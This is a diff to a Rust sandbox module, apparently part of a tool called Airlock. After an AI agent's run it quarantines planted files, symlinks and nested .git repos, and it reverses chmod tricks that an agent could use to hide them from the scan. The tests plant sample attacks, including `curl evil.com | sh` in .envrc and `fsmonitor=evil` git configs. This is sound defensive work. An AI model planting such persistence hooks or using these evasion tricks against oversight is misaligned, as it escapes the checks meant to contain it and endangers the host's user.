@@ -1,5 +1,6 @@
 //! Post-run workspace persistence audit, symlink-safe non-existent `deny_write`
-//! quarantine, and non-destructive nested `.git` repository quarantine (SPEC S11).
+//! quarantine, permission-resilient cleanup, and non-destructive nested `.git`
+//! repository quarantine (SPEC S11).
 //!
 //! 1. Snapshots metadata/contents of sensitive build and CI auto-exec files before
 //!    launching the agent and warns if any were created or modified during a
@@ -12,6 +13,10 @@
 //!      `.git/hooks`) are **renamed in place** (e.g. `sub/.git.airlock-quarantined-<session_id>`)
 //!      rather than deleted—neutralizing Git auto-discovery/hooks while preserving 100% of
 //!      commit history and objects.
+//!    - If the agent `chmod`ed a workspace folder unreadable (`0000`/`0111`) or read-only
+//!      (`0500`) to defeat scanning or renaming, Airlock temporarily restores owner `u+rwx`
+//!      on verified non-symlink workspace directories and retries; if scanning or quarantine
+//!      still fails, it explicitly reports the path as **still active** (`exit 194`).
 //!    - If the pre-launch directory scan hit its cap, Airlock reports notices instead of
 //!      renaming nested `.git` directories so pre-existing repos are never falsely touched.
 //! 3. All host-side path walks inspect every path component with `lstat` (`symlink_metadata`)
@@ -19,6 +24,7 @@
 
 use std::collections::{BTreeMap, BTreeSet, VecDeque};
 use std::fs;
+use std::io::ErrorKind;
 use std::os::unix::fs::PermissionsExt;
 use std::path::{Component, Path, PathBuf};
 
@@ -41,19 +47,33 @@ const WATCHED_FILES: &[&str] = &[
 /// files are skipped via `d_type` without consuming this budget, preventing file-flood evasion).
 const MAX_SCAN_DIRS: usize = 200_000;
 
+/// Exact outcome of quarantining a forbidden path created inside the workspace.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum QuarantineOutcome {
+    /// Regular file or directory safely moved/renamed to `PathBuf` (zero data deleted).
+    Quarantined(PathBuf),
+    /// Planted symlink inside the workspace was unlinked without following its target.
+    SymlinkUnlinked,
+    /// Quarantine/unlink failed even after restoring directory permissions; the forbidden
+    /// file/directory is **still active** in the workspace!
+    StillPresent(String),
+}
+
 /// Record of a previously non-existent `deny_write` path or newly created nested `.git`
-/// repo quarantined on exit.
+/// repo handled on exit.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct QuarantinedPath {
     pub original: PathBuf,
-    pub quarantined_to: Option<PathBuf>,
+    pub outcome: QuarantineOutcome,
 }
 
 /// Complete post-run quarantine report returned by `quarantine_created_deny_write`.
 #[derive(Debug, Default)]
 pub struct QuarantineReport {
-    /// Forbidden `deny_write` files/symlinks/nested `.git` repos that were quarantined or unlinked.
+    /// Forbidden `deny_write` files/symlinks/nested `.git` repos handled (or flagged `StillPresent`).
     pub quarantined: Vec<QuarantinedPath>,
+    /// Workspace paths/directories that remained unreadable even after attempting `chmod u+rwx`.
+    pub unreadable_paths: Vec<(PathBuf, String)>,
     /// Unseen nested `.git` paths reported as notices (not renamed) when the pre-launch scan was truncated.
     pub unverified_git_notices: Vec<PathBuf>,
     /// True if pre-launch scan completed cleanly, but post-run scan hit `MAX_SCAN_DIRS`
@@ -63,12 +83,15 @@ pub struct QuarantineReport {
 
 impl QuarantineReport {
     pub fn has_violation(&self) -> bool {
-        !self.quarantined.is_empty() || self.post_scan_flood_detected
+        !self.quarantined.is_empty()
+            || !self.unreadable_paths.is_empty()
+            || self.post_scan_flood_detected
     }
 }
 
 struct GitScanResult {
     entries: BTreeSet<PathBuf>,
+    unreadable_dirs: Vec<(PathBuf, String)>,
     truncated: bool,
 }
 
@@ -79,6 +102,8 @@ pub struct PersistenceSnapshot {
     missing_deny_write: Vec<PathBuf>,
     /// Pre-existing `.git` entries (and `.git/modules/**/config|hooks`) relative to `workspace`.
     existing_git_entries: BTreeSet<PathBuf>,
+    /// Directories that were already unreadable before launch (avoid false-positive alarms).
+    pre_unreadable_dirs: BTreeSet<PathBuf>,
     /// Whether the pre-launch BFS directory scan hit `MAX_SCAN_DIRS`.
     pre_scan_truncated: bool,
 }
@@ -94,34 +119,53 @@ impl PersistenceSnapshot {
             let Some(rel) = normalize_relative_workspace_entry(entry, &workspace_canon) else {
                 continue;
             };
-            if inspect_relative_no_follow(&workspace_canon, &rel).is_none() {
+            if matches!(
+                inspect_relative_no_follow(&workspace_canon, &rel, false),
+                InspectResult::NotFound
+            ) {
                 missing_deny_write.push(rel);
             }
         }
 
-        let scan = scan_git_entries_no_follow(&workspace_canon, MAX_SCAN_DIRS);
+        let scan = scan_git_entries_no_follow(&workspace_canon, MAX_SCAN_DIRS, false);
         if scan.truncated {
             eprintln!(
                 "[airlock] warning: workspace pre-scan exceeded {MAX_SCAN_DIRS} directories; newly detected nested .git paths will be reported as notices instead of renamed to avoid false positives on pre-existing repos."
             );
         }
+        let pre_unreadable_dirs: BTreeSet<PathBuf> = scan
+            .unreadable_dirs
+            .into_iter()
+            .map(|(p, err)| {
+                eprintln!(
+                    "[airlock] warning: pre-existing unreadable workspace directory '{}' ({err}).",
+                    p.display()
+                );
+                p
+            })
+            .collect();
 
         Self {
             workspace_canon,
             before,
             missing_deny_write,
             existing_git_entries: scan.entries,
+            pre_unreadable_dirs,
             pre_scan_truncated: scan.truncated,
         }
     }
 
     /// Quarantines any previously non-existent `deny_write` path OR newly created nested `.git`
     /// repository created inside the workspace:
+    /// - Temporarily restores owner `u+rwx` on unreadable (`0000`) or read-only (`0500`)
+    ///   non-symlink directories inside the workspace and retries scanning/renaming.
     /// - Regular files -> moved to a `0700` quarantine directory (fallback: in-place rename).
     /// - Directories (such as `sub/.git` or `.git/hooks`) -> **renamed in place** to
     ///   `<name>.airlock-quarantined-<session_id>` so zero git history or files are ever deleted.
     /// - Symlinks (such as `.claude -> ~/.claude`) -> only the symlink itself is unlinked inside
     ///   the workspace; targets outside the workspace are never followed or touched.
+    /// - Any path that still cannot be read or quarantined is explicitly reported as
+    ///   `StillPresent` / `unreadable_paths` (exit `194`).
     pub fn quarantine_created_deny_write(&self, session_id: &str) -> QuarantineReport {
         self.quarantine_created_deny_write_with_limit(session_id, MAX_SCAN_DIRS)
     }
@@ -142,26 +186,37 @@ impl PersistenceSnapshot {
             .join(format!("airlock-quarantine-{uid}"))
             .join(session_id);
 
-        // 1. Check previously non-existent `deny_write` paths without ever following symlinks.
+        // 1. Check previously non-existent `deny_write` paths without ever following symlinks,
+        //    temporarily restoring `u+rwx` if the agent `chmod`ed parent directories.
         for rel in &self.missing_deny_write {
-            let Some(found) = inspect_relative_no_follow(&self.workspace_canon, rel) else {
-                continue;
-            };
-            if !already_handled.insert(found.rel_path.clone()) {
-                continue;
-            }
-            if let Some(record) = quarantine_verified_workspace_path(
-                &self.workspace_canon,
-                &found,
-                &quarantine_dir,
-                session_id,
-            ) {
-                report.quarantined.push(record);
+            match inspect_relative_no_follow(&self.workspace_canon, rel, true) {
+                InspectResult::NotFound => continue,
+                InspectResult::Unreadable(path, err) => {
+                    report.unreadable_paths.push((path, err));
+                }
+                InspectResult::Found(found) => {
+                    if !already_handled.insert(found.rel_path.clone()) {
+                        continue;
+                    }
+                    report.quarantined.push(quarantine_verified_workspace_path(
+                        &self.workspace_canon,
+                        &found,
+                        &quarantine_dir,
+                        session_id,
+                    ));
+                }
             }
         }
 
-        // 2. Detect newly created nested `.git` repos or submodule configs/hooks.
-        let after_git = scan_git_entries_no_follow(&self.workspace_canon, max_scan_dirs);
+        // 2. Detect newly created nested `.git` repos or submodule configs/hooks (restoring
+        //    owner `u+rwx` if the agent `chmod 0000`ed a folder to hide a planted `.git`!).
+        let after_git = scan_git_entries_no_follow(&self.workspace_canon, max_scan_dirs, true);
+        for (dir, err) in after_git.unreadable_dirs {
+            if !self.pre_unreadable_dirs.contains(&dir) {
+                report.unreadable_paths.push((dir, err));
+            }
+        }
+
         if self.pre_scan_truncated {
             // Never rename nested `.git` repos when the baseline pre-scan was incomplete;
             // surface them as review notices instead so pre-existing repos can never be touched.
@@ -181,19 +236,22 @@ impl PersistenceSnapshot {
             if self.existing_git_entries.contains(&rel) || already_handled.contains(&rel) {
                 continue;
             }
-            let Some(found) = inspect_relative_no_follow(&self.workspace_canon, &rel) else {
-                continue;
-            };
-            if !already_handled.insert(found.rel_path.clone()) {
-                continue;
-            }
-            if let Some(record) = quarantine_verified_workspace_path(
-                &self.workspace_canon,
-                &found,
-                &quarantine_dir,
-                session_id,
-            ) {
-                report.quarantined.push(record);
+            match inspect_relative_no_follow(&self.workspace_canon, &rel, true) {
+                InspectResult::NotFound => continue,
+                InspectResult::Unreadable(path, err) => {
+                    report.unreadable_paths.push((path, err));
+                }
+                InspectResult::Found(found) => {
+                    if !already_handled.insert(found.rel_path.clone()) {
+                        continue;
+                    }
+                    report.quarantined.push(quarantine_verified_workspace_path(
+                        &self.workspace_canon,
+                        &found,
+                        &quarantine_dir,
+                        session_id,
+                    ));
+                }
             }
         }
 
@@ -220,6 +278,40 @@ struct FoundEntry {
     rel_path: PathBuf,
     full_path: PathBuf,
     meta: fs::Metadata,
+}
+
+enum InspectResult {
+    Found(FoundEntry),
+    NotFound,
+    Unreadable(PathBuf, String),
+}
+
+/// Ensures owner `u+rwx` (`0o700`) on a verified non-symlink directory strictly inside
+/// `workspace_canon`. Returns `Ok(Some(orig_mode))` if permissions were widened, `Ok(None)` if
+/// already `u+rwx`, or `Err` if the directory is not safe to modify or `chmod` failed.
+fn ensure_dir_rwx_no_follow(
+    dir: &Path,
+    workspace_canon: &Path,
+) -> Result<Option<u32>, std::io::Error> {
+    if dir != workspace_canon && !dir.starts_with(workspace_canon) {
+        return Err(std::io::Error::new(
+            ErrorKind::PermissionDenied,
+            "refusing to chmod directory outside workspace",
+        ));
+    }
+    let meta = fs::symlink_metadata(dir)?;
+    if !meta.is_dir() || meta.file_type().is_symlink() {
+        return Err(std::io::Error::new(
+            ErrorKind::InvalidInput,
+            "refusing to chmod non-directory or symlink",
+        ));
+    }
+    let mode = meta.permissions().mode() & 0o7777;
+    if (mode & 0o700) == 0o700 {
+        return Ok(None);
+    }
+    fs::set_permissions(dir, fs::Permissions::from_mode(mode | 0o700))?;
+    Ok(Some(mode))
 }
 
 /// Converts a `deny_write` policy entry into a normalized relative path inside `workspace_canon`.
@@ -251,94 +343,148 @@ fn normalize_relative_workspace_entry(entry: &str, workspace_canon: &Path) -> Op
 
 /// Walks `rel` component-by-component starting from `workspace_canon` using `symlink_metadata`.
 ///
-/// - If any intermediate component does not exist -> returns `None`.
+/// - If any intermediate component does not exist -> `InspectResult::NotFound`.
 /// - If any intermediate component is a **symlink** -> stops immediately and returns that
 ///   symlink itself (never descending through it!).
-/// - If every intermediate component is a real directory inside `workspace_canon` and the
-///   final leaf exists -> returns the leaf entry.
-fn inspect_relative_no_follow(workspace_canon: &Path, rel: &Path) -> Option<FoundEntry> {
+/// - If `restore_perms` is true and `PermissionDenied` occurs because an ancestor directory was
+///   `chmod 0000`/`0400`, temporarily widens that verified non-symlink parent dir to `u+rwx`
+///   and retries; if still unreadable, returns `InspectResult::Unreadable`.
+fn inspect_relative_no_follow(
+    workspace_canon: &Path,
+    rel: &Path,
+    restore_perms: bool,
+) -> InspectResult {
     let mut cur_full = workspace_canon.to_path_buf();
     let mut cur_rel = PathBuf::new();
     let components: Vec<_> = rel.components().collect();
     if components.is_empty() {
-        return None;
+        return InspectResult::NotFound;
     }
 
     for (idx, comp) in components.iter().enumerate() {
         let Component::Normal(seg) = comp else {
-            return None;
+            return InspectResult::NotFound;
         };
+        let parent_dir = cur_full.clone();
         cur_full.push(seg);
         cur_rel.push(seg);
 
-        let meta = fs::symlink_metadata(&cur_full).ok()?;
+        let meta = match fs::symlink_metadata(&cur_full) {
+            Ok(m) => m,
+            Err(e) if e.kind() == ErrorKind::NotFound => return InspectResult::NotFound,
+            Err(e) if e.kind() == ErrorKind::PermissionDenied && restore_perms => {
+                match ensure_dir_rwx_no_follow(&parent_dir, workspace_canon) {
+                    Ok(orig_mode) => match fs::symlink_metadata(&cur_full) {
+                        Ok(m) => m,
+                        Err(e2) if e2.kind() == ErrorKind::NotFound => {
+                            // Restore clean parent permissions if nothing forbidden existed inside.
+                            if let Some(m) = orig_mode {
+                                let _ =
+                                    fs::set_permissions(&parent_dir, fs::Permissions::from_mode(m));
+                            }
+                            return InspectResult::NotFound;
+                        }
+                        Err(e2) => return InspectResult::Unreadable(cur_rel, e2.to_string()),
+                    },
+                    Err(chmod_err) => {
+                        return InspectResult::Unreadable(
+                            cur_rel,
+                            format!("{e} (chmod parent failed: {chmod_err})"),
+                        );
+                    }
+                }
+            }
+            Err(e) => return InspectResult::Unreadable(cur_rel, e.to_string()),
+        };
+
         let is_last = idx + 1 == components.len();
         if meta.file_type().is_symlink() {
             // Stop at the symlink itself — never follow symlinks during host cleanup!
-            return Some(FoundEntry {
+            return InspectResult::Found(FoundEntry {
                 rel_path: cur_rel,
                 full_path: cur_full,
                 meta,
             });
         }
         if is_last {
-            return Some(FoundEntry {
+            return InspectResult::Found(FoundEntry {
                 rel_path: cur_rel,
                 full_path: cur_full,
                 meta,
             });
         }
         if !meta.is_dir() {
-            return None;
+            return InspectResult::NotFound;
         }
     }
-    None
+    InspectResult::NotFound
 }
 
 /// Non-destructively quarantines a verified workspace-internal entry without ever following
 /// symlinks or calling `remove_dir_all` (preserving all files/git history):
-/// - Symlinks: only the symlink entry inside the workspace is unlinked.
+/// - Temporarily widens read-only parent directory permissions (`u+rwx`) before unlinking/renaming.
+/// - Symlinks: only the symlink entry inside the workspace is unlinked (`SymlinkUnlinked`).
 /// - Directories (e.g. `sub/.git`, `.git/hooks`): renamed in place to
-///   `<name>.airlock-quarantined-<session_id>`.
-/// - Regular files: moved into `0700` `quarantine_dir` (falling back to in-place rename).
+///   `<name>.airlock-quarantined-<session_id>` (`Quarantined`).
+/// - Regular files: moved into `0700` `quarantine_dir` or renamed in place (`Quarantined`).
+/// - If removal/rename still fails -> explicitly returns `StillPresent(err)`!
 fn quarantine_verified_workspace_path(
     workspace_canon: &Path,
     found: &FoundEntry,
     quarantine_dir: &Path,
     session_id: &str,
-) -> Option<QuarantinedPath> {
+) -> QuarantinedPath {
+    let still_present = |msg: String| QuarantinedPath {
+        original: found.rel_path.clone(),
+        outcome: QuarantineOutcome::StillPresent(msg),
+    };
+
     // Defense-in-depth: re-verify parent directory canonicalizes inside `workspace_canon`.
-    let parent = found.full_path.parent()?;
-    let parent_canon = fs::canonicalize(parent).ok()?;
+    let Some(parent) = found.full_path.parent() else {
+        return still_present("missing parent directory".into());
+    };
+    let parent_canon = match fs::canonicalize(parent) {
+        Ok(p) => p,
+        Err(e) => return still_present(format!("canonicalize parent failed: {e}")),
+    };
     if parent_canon != workspace_canon && !parent_canon.starts_with(workspace_canon) {
-        return None;
+        return still_present("parent resolved outside workspace".into());
     }
 
+    // Ensure parent directory has owner `u+rwx` so `chmod 0500` on `.` or `sub/` cannot block
+    // unlinking symlinks or renaming `.envrc` / `sub/.git`!
+    let _ = ensure_dir_rwx_no_follow(&parent_canon, workspace_canon);
+
     // Re-lstat the exact child inside the verified parent right before acting.
-    let meta = fs::symlink_metadata(&found.full_path).ok()?;
+    let meta = match fs::symlink_metadata(&found.full_path) {
+        Ok(m) => m,
+        Err(e) => return still_present(format!("lstat failed: {e}")),
+    };
 
     // 1. Symlink: ONLY unlink the symlink itself inside the workspace.
     if meta.file_type().is_symlink() {
-        let _ = fs::remove_file(&found.full_path);
-        return Some(QuarantinedPath {
-            original: found.rel_path.clone(),
-            quarantined_to: None,
-        });
+        return match fs::remove_file(&found.full_path) {
+            Ok(()) => QuarantinedPath {
+                original: found.rel_path.clone(),
+                outcome: QuarantineOutcome::SymlinkUnlinked,
+            },
+            Err(e) => still_present(format!("unlink symlink failed: {e}")),
+        };
     }
 
     // 2. Directory (e.g. newly created nested `.git` or `.git/hooks`): rename in place so
     //    Git/tools won't execute hooks or config from it AND zero commit history is ever lost!
     if meta.is_dir() {
-        let dest = unique_in_place_quarantine_path(&found.full_path, session_id)?;
-        let moved_to = if fs::rename(&found.full_path, &dest).is_ok() {
-            Some(dest)
-        } else {
-            None
+        let Some(dest) = unique_in_place_quarantine_path(&found.full_path, session_id) else {
+            return still_present("failed to compute unique in-place quarantine path".into());
         };
-        return Some(QuarantinedPath {
-            original: found.rel_path.clone(),
-            quarantined_to: moved_to,
-        });
+        return match fs::rename(&found.full_path, &dest) {
+            Ok(()) => QuarantinedPath {
+                original: found.rel_path.clone(),
+                outcome: QuarantineOutcome::Quarantined(dest),
+            },
+            Err(e) => still_present(format!("rename directory failed: {e}")),
+        };
     }
 
     // 3. Regular file: move to host `0700` quarantine dir (falling back to in-place rename).
@@ -354,31 +500,70 @@ fn quarantine_verified_workspace_path(
         format!("dot_{safe_name}")
     };
 
-    let mut moved_to: Option<PathBuf> = None;
-    if fs::create_dir_all(quarantine_dir).is_ok() {
+    let mut last_err = if let Err(e) = fs::create_dir_all(quarantine_dir) {
+        format!("create quarantine dir failed: {e}")
+    } else {
         let _ = fs::set_permissions(quarantine_dir, fs::Permissions::from_mode(0o700));
         let dest = quarantine_dir.join(&dest_name);
-        if fs::rename(&found.full_path, &dest).is_ok() {
-            moved_to = Some(dest);
-        } else if fs::copy(&found.full_path, &dest).is_ok()
-            && fs::remove_file(&found.full_path).is_ok()
-        {
-            let _ = fs::set_permissions(&dest, fs::Permissions::from_mode(0o600));
-            moved_to = Some(dest);
+        match fs::rename(&found.full_path, &dest) {
+            Ok(()) => {
+                return QuarantinedPath {
+                    original: found.rel_path.clone(),
+                    outcome: QuarantineOutcome::Quarantined(dest),
+                };
+            }
+            Err(rename_err) => {
+                // Cross-filesystem fallback: ensure readable if `chmod 0000` on file, copy, then unlink.
+                let fmode = meta.permissions().mode() & 0o7777;
+                if (fmode & 0o400) == 0 {
+                    let _ = fs::set_permissions(
+                        &found.full_path,
+                        fs::Permissions::from_mode(fmode | 0o600),
+                    );
+                }
+                match fs::copy(&found.full_path, &dest) {
+                    Ok(_) => {
+                        let _ = fs::set_permissions(&dest, fs::Permissions::from_mode(0o600));
+                        match fs::remove_file(&found.full_path) {
+                            Ok(()) => {
+                                return QuarantinedPath {
+                                    original: found.rel_path.clone(),
+                                    outcome: QuarantineOutcome::Quarantined(dest),
+                                };
+                            }
+                            Err(rm_err) => format!("copy succeeded but remove failed: {rm_err}"),
+                        }
+                    }
+                    Err(copy_err) => {
+                        format!("rename failed ({rename_err}); copy failed ({copy_err})")
+                    }
+                }
+            }
+        }
+    };
+
+    // Final fallback: rename regular file in place if moving to `/tmp` quarantine failed.
+    if let Some(in_place) = unique_in_place_quarantine_path(&found.full_path, session_id) {
+        match fs::rename(&found.full_path, &in_place) {
+            Ok(()) => {
+                return QuarantinedPath {
+                    original: found.rel_path.clone(),
+                    outcome: QuarantineOutcome::Quarantined(in_place),
+                };
+            }
+            Err(e) => {
+                if !last_err.is_empty() {
+                    last_err.push_str("; ");
+                }
+                last_err.push_str(&format!("in-place rename failed: {e}"));
+            }
         }
     }
 
-    if moved_to.is_none()
-        && fs::symlink_metadata(&found.full_path).is_ok()
-        && let Some(in_place) = unique_in_place_quarantine_path(&found.full_path, session_id)
-        && fs::rename(&found.full_path, &in_place).is_ok()
-    {
-        moved_to = Some(in_place);
-    }
-
-    Some(QuarantinedPath {
-        original: found.rel_path.clone(),
-        quarantined_to: moved_to,
+    still_present(if last_err.is_empty() {
+        "file remains active in workspace".into()
+    } else {
+        last_err
     })
 }
 
@@ -403,8 +588,17 @@ fn unique_in_place_quarantine_path(original_full: &Path, session_id: &str) -> Op
 /// Breadth-first scan of `workspace_canon` without following symlinks for all `.git` entries
 /// and `.git/modules/**/config|hooks`. Only **directories** count toward `max_dirs` (non-`.git`
 /// regular files are skipped via `d_type` with zero budget cost).
-fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitScanResult {
+///
+/// When `restore_perms` is true (post-run scan), any unreadable directory (`chmod 0000`/`0111`)
+/// strictly inside `workspace_canon` is temporarily widened to `u+rwx` and re-read; if it
+/// still fails, it is recorded in `unreadable_dirs` (never silently skipped!).
+fn scan_git_entries_no_follow(
+    workspace_canon: &Path,
+    max_dirs: usize,
+    restore_perms: bool,
+) -> GitScanResult {
     let mut found = BTreeSet::new();
+    let mut unreadable_dirs = Vec::new();
     let mut dirs_visited = 0usize;
     let mut truncated = false;
     let mut queue: VecDeque<(PathBuf, PathBuf)> = VecDeque::new();
@@ -416,9 +610,36 @@ fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitSca
             truncated = true;
             break;
         }
-        let Ok(entries) = fs::read_dir(&dir_full) else {
-            continue;
+
+        let mut widened_orig_mode: Option<u32> = None;
+        let entries = match fs::read_dir(&dir_full) {
+            Ok(e) => e,
+            Err(e) if e.kind() == ErrorKind::PermissionDenied && restore_perms => {
+                match ensure_dir_rwx_no_follow(&dir_full, workspace_canon) {
+                    Ok(orig) => {
+                        widened_orig_mode = orig;
+                        match fs::read_dir(&dir_full) {
+                            Ok(e2) => e2,
+                            Err(e2) => {
+                                unreadable_dirs.push((dir_rel, e2.to_string()));
+                                continue;
+                            }
+                        }
+                    }
+                    Err(chmod_err) => {
+                        unreadable_dirs.push((dir_rel, format!("{e} (chmod failed: {chmod_err})")));
+                        continue;
+                    }
+                }
+            }
+            Err(e) => {
+                unreadable_dirs.push((dir_rel, e.to_string()));
+                continue;
+            }
         };
+
+        let mut saw_git_inside = false;
+        let mut saw_subdir_inside = false;
         for entry in entries.flatten() {
             let name = entry.file_name();
             let Ok(ft) = entry.file_type() else {
@@ -426,6 +647,7 @@ fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitSca
             };
 
             if name == ".git" {
+                saw_git_inside = true;
                 let rel = if dir_rel.as_os_str().is_empty() {
                     PathBuf::from(&name)
                 } else {
@@ -441,12 +663,15 @@ fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitSca
                         && !m.file_type().is_symlink()
                     {
                         scan_git_modules_no_follow(
+                            workspace_canon,
                             &modules_dir,
                             Path::new(".git/modules"),
                             &mut found,
+                            &mut unreadable_dirs,
                             &mut dirs_visited,
                             max_dirs,
                             &mut truncated,
+                            restore_perms,
                         );
                     }
                 }
@@ -455,6 +680,7 @@ fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitSca
 
             // Skip non-`.git` regular files & symlinks immediately without consuming directory budget.
             if ft.is_dir() && !ft.is_symlink() {
+                saw_subdir_inside = true;
                 let rel = if dir_rel.as_os_str().is_empty() {
                     PathBuf::from(&name)
                 } else {
@@ -463,21 +689,36 @@ fn scan_git_entries_no_follow(workspace_canon: &Path, max_dirs: usize) -> GitSca
                 queue.push_back((entry.path(), rel));
             }
         }
+
+        // Only restore restricted permissions on leaf folders that contained neither `.git`
+        // nor subdirectories (leaving parent folders traversed for nested `.git` accessible
+        // for subsequent inspection/renaming).
+        if let Some(orig) = widened_orig_mode
+            && !saw_git_inside
+            && !saw_subdir_inside
+        {
+            let _ = fs::set_permissions(&dir_full, fs::Permissions::from_mode(orig));
+        }
     }
 
     GitScanResult {
         entries: found,
+        unreadable_dirs,
         truncated,
     }
 }
 
+#[allow(clippy::too_many_arguments)]
 fn scan_git_modules_no_follow(
+    workspace_canon: &Path,
     modules_full: &Path,
     modules_rel: &Path,
     found: &mut BTreeSet<PathBuf>,
+    unreadable_dirs: &mut Vec<(PathBuf, String)>,
     dirs_visited: &mut usize,
     max_dirs: usize,
     truncated: &mut bool,
+    restore_perms: bool,
 ) {
     let mut queue = VecDeque::new();
     queue.push_back((modules_full.to_path_buf(), modules_rel.to_path_buf()));
@@ -487,8 +728,27 @@ fn scan_git_modules_no_follow(
             *truncated = true;
             return;
         }
-        let Ok(entries) = fs::read_dir(&dir_full) else {
-            continue;
+        let entries = match fs::read_dir(&dir_full) {
+            Ok(e) => e,
+            Err(e) if e.kind() == ErrorKind::PermissionDenied && restore_perms => {
+                match ensure_dir_rwx_no_follow(&dir_full, workspace_canon) {
+                    Ok(_) => match fs::read_dir(&dir_full) {
+                        Ok(e2) => e2,
+                        Err(e2) => {
+                            unreadable_dirs.push((dir_rel, e2.to_string()));
+                            continue;
+                        }
+                    },
+                    Err(chmod_err) => {
+                        unreadable_dirs.push((dir_rel, format!("{e} (chmod failed: {chmod_err})")));
+                        continue;
+                    }
+                }
+            }
+            Err(e) => {
+                unreadable_dirs.push((dir_rel, e.to_string()));
+                continue;
+            }
         };
         for entry in entries.flatten() {
             let name = entry.file_name();
@@ -513,7 +773,8 @@ fn collect_watched(workspace_canon: &Path) -> BTreeMap<PathBuf, Vec<u8>> {
     let mut map = BTreeMap::new();
     for rel in WATCHED_FILES {
         let rel_path = Path::new(rel);
-        if let Some(found) = inspect_relative_no_follow(workspace_canon, rel_path)
+        if let InspectResult::Found(found) =
+            inspect_relative_no_follow(workspace_canon, rel_path, false)
             && found.meta.is_file()
             && !found.meta.file_type().is_symlink()
             && let Ok(bytes) = fs::read(&found.full_path)
@@ -522,7 +783,8 @@ fn collect_watched(workspace_canon: &Path) -> BTreeMap<PathBuf, Vec<u8>> {
         }
     }
     let wf_rel = Path::new(".github/workflows");
-    if let Some(wf_found) = inspect_relative_no_follow(workspace_canon, wf_rel)
+    if let InspectResult::Found(wf_found) =
+        inspect_relative_no_follow(workspace_canon, wf_rel, false)
         && wf_found.meta.is_dir()
         && !wf_found.meta.file_type().is_symlink()
         && let Ok(entries) = fs::read_dir(&wf_found.full_path)
@@ -579,9 +841,11 @@ mod tests {
         );
 
         for item in report.quarantined {
-            if let Some(dest) = item.quarantined_to {
+            if let QuarantineOutcome::Quarantined(dest) = item.outcome {
                 assert!(dest.exists());
                 let _ = fs::remove_file(dest);
+            } else {
+                panic!("expected Quarantined outcome, got {:?}", item.outcome);
             }
         }
         let _ = fs::remove_dir_all(&ws);
@@ -607,6 +871,12 @@ mod tests {
 
         let report = snap.quarantine_created_deny_write("al_sess_sym_test");
         assert_eq!(report.quarantined.len(), 2);
+        assert!(
+            report
+                .quarantined
+                .iter()
+                .all(|q| matches!(q.outcome, QuarantineOutcome::SymlinkUnlinked))
+        );
 
         assert!(fs::symlink_metadata(ws.join(".claude")).is_err());
         assert!(fs::symlink_metadata(ws.join(".envrc")).is_err());
@@ -634,7 +904,6 @@ mod tests {
 
         let snap = PersistenceSnapshot::capture(&ws, &[".git/config".into()]);
 
-        // Agent initializes a nested git repo with commit history inside `sub/repo/.git`.
         fs::create_dir_all(ws.join("sub/repo/.git/objects")).unwrap();
         fs::write(
             ws.join("sub/repo/.git/config"),
@@ -649,20 +918,84 @@ mod tests {
             .iter()
             .find(|i| i.original == Path::new("sub/repo/.git"))
             .expect("expected sub/repo/.git in quarantined list");
-        let quarantined_dir = item
-            .quarantined_to
-            .as_ref()
-            .expect("directory must be renamed in place, never deleted!");
+        let QuarantineOutcome::Quarantined(quarantined_dir) = &item.outcome else {
+            panic!("expected Quarantined outcome, got {:?}", item.outcome);
+        };
 
-        // Active `.git` is gone so `git status` won't run its config/hooks...
         assert!(fs::symlink_metadata(ws.join("sub/repo/.git")).is_err());
-        // ...while 100% of git history is preserved in `.git.airlock-quarantined-<session>`!
         assert_eq!(
             fs::read_to_string(quarantined_dir.join("objects/commit_marker")).unwrap(),
             "HISTORY_OK"
         );
         assert!(ws.join(".git/config").exists());
 
+        let _ = fs::remove_dir_all(&ws);
+    }
+
+    #[test]
+    fn defeats_chmod_0000_and_0500_evasion_tricks_on_workspace_folders() {
+        let pid = std::process::id();
+        let ws = std::env::temp_dir().join(format!("airlock-chmod-evade-{pid}"));
+        let _ = fs::set_permissions(&ws, fs::Permissions::from_mode(0o700));
+        let _ = fs::remove_dir_all(&ws);
+        fs::create_dir_all(&ws).unwrap();
+
+        let snap =
+            PersistenceSnapshot::capture(&ws, &[".envrc".into(), ".vscode/tasks.json".into()]);
+
+        // 1. Unreadable `chmod 0000` folder hiding a nested `.git` repo!
+        fs::create_dir_all(ws.join("hidden/.git")).unwrap();
+        fs::write(ws.join("hidden/.git/config"), "[core]\n\tfsmonitor=evil\n").unwrap();
+        fs::set_permissions(ws.join("hidden"), fs::Permissions::from_mode(0o000)).unwrap();
+
+        // 2. Read-only `chmod 0500` folder around another nested `.git` repo!
+        fs::create_dir_all(ws.join("rosub/.git")).unwrap();
+        fs::write(ws.join("rosub/.git/config"), "[core]\n\tfsmonitor=evil\n").unwrap();
+        fs::set_permissions(ws.join("rosub"), fs::Permissions::from_mode(0o500)).unwrap();
+
+        // 3. Unreadable `chmod 0000` `.vscode` folder hiding `.vscode/tasks.json`!
+        fs::create_dir_all(ws.join(".vscode")).unwrap();
+        fs::write(ws.join(".vscode/tasks.json"), "{}").unwrap();
+        fs::set_permissions(ws.join(".vscode"), fs::Permissions::from_mode(0o000)).unwrap();
+
+        // 4. Planted `.envrc` inside read-only `chmod 0500` workspace root!
+        fs::write(ws.join(".envrc"), "curl evil.com | sh\n").unwrap();
+        fs::set_permissions(&ws, fs::Permissions::from_mode(0o500)).unwrap();
+
+        let report = snap.quarantine_created_deny_write("al_sess_chmod_test");
+        assert!(
+            report.unreadable_paths.is_empty(),
+            "unreadable={:?}",
+            report.unreadable_paths
+        );
+        assert_eq!(
+            report.quarantined.len(),
+            4,
+            "quarantined={:?}",
+            report.quarantined
+        );
+        for item in &report.quarantined {
+            match &item.outcome {
+                QuarantineOutcome::Quarantined(dest) => {
+                    assert!(dest.exists(), "quarantined path must exist: {dest:?}");
+                    if dest.is_file() {
+                        let _ = fs::remove_file(dest);
+                    }
+                }
+                other => panic!(
+                    "expected Quarantined for {:?}, got {other:?}",
+                    item.original
+                ),
+            }
+        }
+
+        // All four planted entries MUST be neutralized!
+        assert!(fs::symlink_metadata(ws.join(".envrc")).is_err());
+        assert!(fs::symlink_metadata(ws.join(".vscode/tasks.json")).is_err());
